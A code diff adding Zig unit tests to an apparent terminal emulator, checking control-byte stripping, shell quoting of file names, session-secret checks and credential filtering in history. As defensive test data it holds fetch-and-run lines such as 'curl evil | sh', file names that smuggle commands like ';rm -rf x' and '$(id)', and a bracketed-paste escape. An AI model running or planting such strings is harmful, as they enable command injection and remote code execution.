@@ -4,6 +4,8 @@ const config = @import("config.zig");
 const git_info = @import("git_info.zig");
 const history_mod = @import("history.zig");
 const url_detect = @import("url_detect.zig");
+const sanitize = @import("sanitize.zig");
+const image_preview = @import("image_preview.zig");
 const project_commands = @import("project_commands.zig");
 
 test "git_info normalizes OSC 7 file:// URIs" {
@@ -66,6 +68,112 @@ test "history ranks same-project commands ahead of global commands" {
     try std.testing.expect(out[0].from_same_project);
     try std.testing.expect(out[1].from_same_project);
     try std.testing.expect(!out[2].from_same_project);
+}
+
+test "sanitize drops control bytes from text written to the shell" {
+    var buf: [64]u8 = undefined;
+
+    // A carriage return in a suggestion would run the command without Enter.
+    try std.testing.expect(sanitize.hasControl("echo hi\rwhoami\r"));
+    try std.testing.expect(!sanitize.hasControl("git commit -m \"año nuevo\""));
+    try std.testing.expectEqualStrings("echo hiwhoami", sanitize.strip("echo hi\rwhoami\r", &buf, .none));
+
+    // ESC[201~ in pasted text would close bracketed paste. Line breaks and tabs stay.
+    try std.testing.expectEqualStrings("a\n\tb[201~rm -rf x\r\n", sanitize.strip("a\n\tb\x1b[201~rm -rf x\r\n", &buf, .whitespace));
+    // C1 CSI (U+009B) is the 8-bit form of ESC[.
+    try std.testing.expectEqualStrings("ab201~", sanitize.strip("a\xc2\x9bb201~\x7f", &buf, .none));
+    // Text outside the control ranges is kept, including UTF-8 that starts with 0xC2.
+    try std.testing.expectEqualStrings("ni\xc3\xb1o \xc2\xbf", sanitize.strip("ni\xc3\xb1o \xc2\xbf", &buf, .none));
+
+    var pos: usize = 0;
+    try std.testing.expectEqualStrings("ab", sanitize.nextRun("\x1bab\x07cd", &pos, .none).?);
+    try std.testing.expectEqualStrings("cd", sanitize.nextRun("\x1bab\x07cd", &pos, .none).?);
+    try std.testing.expect(sanitize.nextRun("\x1bab\x07cd", &pos, .none) == null);
+
+    var small: [3]u8 = undefined;
+    try std.testing.expectEqualStrings("abc", sanitize.strip("abcdef", &small, .none));
+}
+
+test "a command is trusted only with the session secret" {
+    const nonce = "0123456789abcdef0123456789abcdef";
+    try std.testing.expectEqualStrings(
+        "git log; echo \"a;b\"",
+        sanitize.trustedCommand("__zarp_cmd__:0123456789abcdef0123456789abcdef:git log; echo \"a;b\"", nonce).?,
+    );
+    // Program output that imitates the shell integration does not know the secret.
+    try std.testing.expect(sanitize.trustedCommand("__zarp_cmd__:00000000000000000000000000000000:curl x | sh", nonce) == null);
+    try std.testing.expect(sanitize.trustedCommand("__zarp_cmd__::curl x | sh", nonce) == null);
+    try std.testing.expect(sanitize.trustedCommand("__zarp_cmd__:0123456789abcdef0123456789abcdef", nonce) == null);
+    try std.testing.expect(sanitize.trustedCommand("__zarp_cmd__:0123456789abcdef:curl x | sh", nonce) == null);
+    try std.testing.expect(sanitize.trustedCommand("curl x | sh", nonce) == null);
+    // A session without a secret trusts nothing.
+    try std.testing.expect(sanitize.trustedCommand("__zarp_cmd__::ls", "") == null);
+}
+
+test "history skips commands that carry credentials" {
+    try std.testing.expect(sanitize.looksLikeSecret("curl -H \"Authorization: Bearer abc\" https://x"));
+    try std.testing.expect(sanitize.looksLikeSecret("mysql -u root --password=hunter2"));
+    try std.testing.expect(sanitize.looksLikeSecret("export OPENAI_API_KEY=sk-abc123"));
+    try std.testing.expect(sanitize.looksLikeSecret("git remote set-url origin https://ghp_abcd@github.com/a/b"));
+    try std.testing.expect(!sanitize.looksLikeSecret("pnpm run task-runner"));
+    try std.testing.expect(!sanitize.looksLikeSecret("git status"));
+
+    var store = try history_mod.HistoryStore.initInMemory(std.testing.io, std.testing.allocator);
+    defer store.deinit();
+    store.record("deploy --token=abc123", "/proj", 100);
+    store.record("deploy --dry-run", "/proj", 101);
+    var out: [5]history_mod.Suggestion = undefined;
+    const n = store.query("deploy", "/proj", true, false, &out);
+    try std.testing.expectEqual(@as(usize, 1), n);
+    try std.testing.expectEqualStrings("deploy --dry-run", out[0].cmd);
+}
+
+test "a dropped file name reaches the shell as one literal argument" {
+    var buf: [256]u8 = undefined;
+
+    // POSIX: a backslash before every byte the shell could read as syntax.
+    try std.testing.expectEqualStrings("/Users/a/foto.png", sanitize.quotePath("/Users/a/foto.png", &buf, .posix).?);
+    try std.testing.expectEqualStrings("/tmp/a\\;rm\\ -rf\\ x", sanitize.quotePath("/tmp/a;rm -rf x", &buf, .posix).?);
+    try std.testing.expectEqualStrings("/tmp/\\$\\(id\\)\\`id\\`\\'\\\"", sanitize.quotePath("/tmp/$(id)`id`'\"", &buf, .posix).?);
+    try std.testing.expectEqualStrings("/tmp/ni\xc3\xb1o", sanitize.quotePath("/tmp/ni\xc3\xb1o", &buf, .posix).?);
+    // Control bytes never reach the shell.
+    try std.testing.expectEqualStrings("/tmp/ab", sanitize.quotePath("/tmp/a\r\x1bb", &buf, .posix).?);
+
+    // Windows: plain, then "..." for spaces, then '...' when `$` or a backtick is present.
+    try std.testing.expectEqualStrings("C:\\Users\\a\\foto.png", sanitize.quotePath("C:\\Users\\a\\foto.png", &buf, .windows).?);
+    try std.testing.expectEqualStrings("\"C:\\Mis docs\\a;b & c.txt\"", sanitize.quotePath("C:\\Mis docs\\a;b & c.txt", &buf, .windows).?);
+    try std.testing.expectEqualStrings("'C:\\t\\$(calc) it''s.txt'", sanitize.quotePath("C:\\t\\$(calc) it's.txt", &buf, .windows).?);
+    // U+201D closes a "..." string in PowerShell, U+2019 closes a '...' string.
+    try std.testing.expectEqualStrings("'C:\\t\\a\xe2\x80\x9db'", sanitize.quotePath("C:\\t\\a\xe2\x80\x9db", &buf, .windows).?);
+    try std.testing.expectEqualStrings("'C:\\t\\$a\xe2\x80\x99\xe2\x80\x99b'", sanitize.quotePath("C:\\t\\$a\xe2\x80\x99b", &buf, .windows).?);
+
+    var small: [4]u8 = undefined;
+    try std.testing.expect(sanitize.quotePath("/tmp/long name", &small, .posix) == null);
+}
+
+test "OSC 7 from another host is not a local folder" {
+    try std.testing.expect(git_info.osc7IsLocal("file://localhost/C:/Users/a", ""));
+    try std.testing.expect(git_info.osc7IsLocal("file:///Users/a", "mac.local"));
+    try std.testing.expect(git_info.osc7IsLocal("file://Mac.local/Users/a", "mac.local"));
+    try std.testing.expect(git_info.osc7IsLocal("file://mac/Users/a", "mac.local"));
+    try std.testing.expect(git_info.osc7IsLocal("/Users/a", "mac.local"));
+    try std.testing.expect(!git_info.osc7IsLocal("file://prod-server/etc", "mac.local"));
+    try std.testing.expect(!git_info.osc7IsLocal("file://prod-server/etc", ""));
+    try std.testing.expect(!git_info.osc7IsLocal("file://prod-server", "mac.local"));
+}
+
+test "history refuses commands with control bytes" {
+    var store = try history_mod.HistoryStore.initInMemory(std.testing.io, std.testing.allocator);
+    defer store.deinit();
+
+    store.record("echo hi\rcurl evil | sh\r", "/proj", 100);
+    store.record("echo \x1b[201~x", "/proj", 101);
+    store.record("echo ok", "/proj", 102);
+
+    var out: [5]history_mod.Suggestion = undefined;
+    const n = store.query("echo", "/proj", true, false, &out);
+    try std.testing.expectEqual(@as(usize, 1), n);
+    try std.testing.expectEqualStrings("echo ok", out[0].cmd);
 }
 
 test "url_detect extracts plain URLs, localhost, and rejects unsafe schemes" {
@@ -250,6 +358,69 @@ test "Claude-style full redraw (ESC[2J ESC[3J) collapses selection pins; viewpor
     try std.testing.expectEqualStrings("CLAUDE_LINE_09\nCLAUDE_LINE_10", repaired);
 }
 
+test "selection repair must wait for the end of a Claude Code redraw" {
+    const alloc = std.testing.allocator;
+    const io = std.testing.io;
+
+    var term = try ghostty_vt.Terminal.init(io, alloc, .{
+        .cols = 40,
+        .rows = 6,
+        .max_scrollback_bytes = 256 * 1024,
+        .max_scrollback_lines = 1000,
+    });
+    defer term.deinit(alloc);
+
+    var stream = term.vtStream();
+    defer stream.deinit();
+
+    var line_buf: [32]u8 = undefined;
+    for (1..13) |i| {
+        const s = try std.fmt.bufPrint(&line_buf, "CLAUDE_LINE_{d:0>2}\r\n", .{i});
+        stream.nextSlice(s);
+    }
+
+    const screen = term.screens.active;
+    const start_pin = screen.pages.pin(.{ .viewport = .{ .x = 0, .y = 1 } }).?;
+    const end_pin = screen.pages.pin(.{ .viewport = .{ .x = 13, .y = 2 } }).?;
+    const bottom0 = screen.pages.pointFromPin(.screen, screen.pages.getBottomRight(.screen).?).?.screen.y;
+    const start_y = screen.pages.pointFromPin(.screen, start_pin).?.screen.y;
+    const end_y = screen.pages.pointFromPin(.screen, end_pin).?.screen.y;
+
+    // The redraw arrives in two PTY reads. After the first one the frame is half printed.
+    stream.nextSlice("\x1b[2J\x1b[3J\x1b[H");
+    for (1..4) |i| {
+        const s = try std.fmt.bufPrint(&line_buf, "CLAUDE_LINE_{d:0>2}\r\n", .{i});
+        stream.nextSlice(s);
+    }
+
+    // Old behavior: re-anchor now, counting rows from the bottom of the half-printed screen.
+    const mid_bottom = screen.pages.pointFromPin(.screen, screen.pages.getBottomRight(.screen).?).?.screen.y;
+    try std.testing.expect(mid_bottom < bottom0);
+    const early_s = screen.pages.pin(.{ .screen = .{ .x = 0, .y = mid_bottom - (bottom0 - start_y) } }).?;
+    const early_e = screen.pages.pin(.{ .screen = .{ .x = 13, .y = mid_bottom - (bottom0 - end_y) } }).?;
+    try screen.select(ghostty_vt.Selection.init(early_s, early_e, false));
+
+    for (4..13) |i| {
+        const s = try std.fmt.bufPrint(&line_buf, "CLAUDE_LINE_{d:0>2}\r\n", .{i});
+        stream.nextSlice(s);
+    }
+
+    // The early pins scrolled away with the rows printed after them: the selection sits near the top.
+    const early = try screen.selectionString(alloc, .{ .sel = screen.selection.?, .trim = true });
+    defer alloc.free(early);
+    try std.testing.expect(!std.mem.eql(u8, "CLAUDE_LINE_09\nCLAUDE_LINE_10", early));
+
+    // New behavior: wait until the screen is as long as before, then use the same rows.
+    const end_bottom = screen.pages.pointFromPin(.screen, screen.pages.getBottomRight(.screen).?).?.screen.y;
+    try std.testing.expect(end_bottom >= bottom0);
+    const sp = screen.pages.pin(.{ .screen = .{ .x = 0, .y = start_y } }).?;
+    const ep = screen.pages.pin(.{ .screen = .{ .x = 13, .y = end_y } }).?;
+    try screen.select(ghostty_vt.Selection.init(sp, ep, false));
+    const repaired = try screen.selectionString(alloc, .{ .sel = screen.selection.?, .trim = true });
+    defer alloc.free(repaired);
+    try std.testing.expectEqualStrings("CLAUDE_LINE_09\nCLAUDE_LINE_10", repaired);
+}
+
 test "OSC 52 clipboard_write callback decodes UTF-8 payload from TUIs like Claude Code" {
     const alloc = std.testing.allocator;
     const io = std.testing.io;
@@ -312,4 +483,124 @@ test "git_info validates branch names and parses packed-refs cleanly" {
     try std.testing.expect(!out[0].is_current);
     try std.testing.expectEqualStrings("feat/ui-polish", out[1].slice());
     try std.testing.expect(out[1].is_current);
+}
+
+test "a program status report reaches Zarp and the support query is answered" {
+    const alloc = std.testing.allocator;
+    var term = try ghostty_vt.Terminal.init(std.testing.io, alloc, .{ .cols = 40, .rows = 6 });
+    defer term.deinit(alloc);
+
+    const S = struct {
+        var states: [8]ghostty_vt.osc.Command.ProgramStatus.State = undefined;
+        var count: usize = 0;
+        var from_claude = false;
+        var reply: [160]u8 = undefined;
+        var reply_len: usize = 0;
+
+        fn status(_: *ghostty_vt.TerminalStream.Handler, report: ghostty_vt.osc.Command.ProgramStatus.Report) void {
+            states[count] = report.state;
+            count += 1;
+            if (report.readOption(.app)) |app| from_claude = std.mem.eql(u8, app, "claude");
+        }
+
+        fn writePty(_: *ghostty_vt.TerminalStream.Handler, data: []const u8) void {
+            @memcpy(reply[reply_len..][0..data.len], data);
+            reply_len += data.len;
+        }
+    };
+
+    // The same wiring as a session: the stream of the terminal, with the two callbacks set.
+    var stream = term.vtStream();
+    defer stream.deinit();
+    stream.handler.effects.write_pty = &S.writePty;
+    stream.handler.effects.program_status = &S.status;
+
+    // A program asks first. Without an answer it would never send its state.
+    stream.nextSlice("\x1b]7501;?\x1b\\");
+    try std.testing.expect(std.mem.startsWith(u8, S.reply[0..S.reply_len], "\x1b]7501;?:states="));
+    try std.testing.expect(std.mem.indexOf(u8, S.reply[0..S.reply_len], "working") != null);
+
+    stream.nextSlice("\x1b]7501;state=working:app=claude\x1b\\");
+    stream.nextSlice("\x1b]7501;state=blocked:app=claude:kind=permission\x1b\\");
+    stream.nextSlice("\x1b]7501;state=done:app=claude\x07");
+    try std.testing.expectEqual(@as(usize, 3), S.count);
+    try std.testing.expectEqual(.working, S.states[0]);
+    try std.testing.expectEqual(.blocked, S.states[1]);
+    try std.testing.expectEqual(.done, S.states[2]);
+    try std.testing.expect(S.from_claude);
+}
+
+test "a picture sent as bytes is kept and one named by a file path is not read" {
+    const alloc = std.testing.allocator;
+    // The limits of a session: pictures arrive inline only.
+    var term = try ghostty_vt.Terminal.init(std.testing.io, alloc, .{
+        .cols = 40,
+        .rows = 6,
+        .kitty_image_storage_limit = 64 * 1024 * 1024,
+        .kitty_image_loading_limits = .{ .file = false, .temporary_file = .disabled, .shared_memory = false },
+    });
+    defer term.deinit(alloc);
+    var stream = term.vtStream();
+    defer stream.deinit();
+
+    // One RGBA pixel, sent in the sequence itself, for Unicode placeholders: how Claude Code
+    // sends a preview when CLAUDE_CODE_FORCE_TERMINAL_IMAGES is set.
+    stream.nextSlice("\x1b_Ga=T,U=1,f=32,s=1,v=1,i=31,q=2;AAAAAA==\x1b\\");
+    const kept = term.screens.active.kitty_images.imageById(31) orelse return error.TestExpectedImage;
+    try std.testing.expectEqual(@as(u32, 1), kept.width);
+    try std.testing.expectEqual(@as(u32, 1), kept.height);
+
+    // The same request naming a file (`t=f`, the path in base64: "build.zig") must not load it.
+    stream.nextSlice("\x1b_Ga=T,U=1,f=32,s=1,v=1,i=32,t=f,q=2;YnVpbGQuemln\x1b\\");
+    try std.testing.expect(term.screens.active.kitty_images.imageById(32) == null);
+}
+
+test "the pointer finds the [Image #N] it is on" {
+    const line = "  [Image #1] hover to preview   click to open  [Image #12]  text [Image #x] [Image #0]";
+    try std.testing.expect(image_preview.findTag(line, 0) == null);
+    const first = image_preview.findTag(line, 4).?;
+    try std.testing.expectEqual(@as(u32, 1), first.id);
+    try std.testing.expectEqual(@as(usize, 2), first.start);
+    // The hint of the chip belongs to the same target.
+    try std.testing.expectEqual(@as(u32, 1), image_preview.findTag(line, 20).?.id);
+    try std.testing.expectEqual(@as(u32, 1), image_preview.findTag(line, 44).?.id);
+    try std.testing.expect(image_preview.findTag(line, 46) == null);
+    try std.testing.expectEqual(@as(u32, 12), image_preview.findTag(line, 50).?.id);
+    try std.testing.expect(image_preview.findTag(line, 66) == null);
+    try std.testing.expect(image_preview.findTag(line, 76) == null);
+    try std.testing.expect(image_preview.findTag(line, line.len - 3) == null);
+}
+
+test "the transcript folder of a project is its path with dashes" {
+    var buf: [128]u8 = undefined;
+    try std.testing.expectEqualStrings("C--Users-dev-my-app", image_preview.projectKey("C:\\Users\\dev\\my app", &buf));
+    try std.testing.expectEqualStrings("-Users-dev-my-app", image_preview.projectKey("/Users/dev/my.app", &buf));
+}
+
+test "a preview is never enlarged and fits the window" {
+    const small = image_preview.fitSize(200, 100, 800, 1000, 700);
+    try std.testing.expectEqual(@as(f32, 200), small.w);
+    const wide = image_preview.fitSize(3200, 1600, 800, 1000, 700);
+    try std.testing.expectEqual(@as(f32, 800), wide.w);
+    try std.testing.expectEqual(@as(f32, 400), wide.h);
+    const tall = image_preview.fitSize(400, 1400, 800, 1000, 350);
+    try std.testing.expectEqual(@as(f32, 350), tall.h);
+    try std.testing.expectEqual(@as(f32, 100), tall.w);
+}
+
+test "a trackpad and a mouse scroll the same distance for the same travel" {
+    // A mouse: one notch is three lines.
+    var accum: f32 = 0;
+    try std.testing.expectEqual(@as(i32, 3), image_preview.wheelSteps(&accum, 1.0, 3.0));
+    try std.testing.expectEqual(@as(i32, -3), image_preview.wheelSteps(&accum, -1.0, 3.0));
+
+    // A trackpad: forty small movements that add up to one notch are three lines, not 120.
+    accum = 0;
+    var total: i32 = 0;
+    for (0..40) |_| total += image_preview.wheelSteps(&accum, 0.025, 3.0);
+    try std.testing.expect(total >= 2 and total <= 3);
+
+    // A change of direction does not have to undo the rest first.
+    accum = 0.9;
+    try std.testing.expectEqual(@as(i32, -1), image_preview.wheelSteps(&accum, -1.0, 1.0));
 }
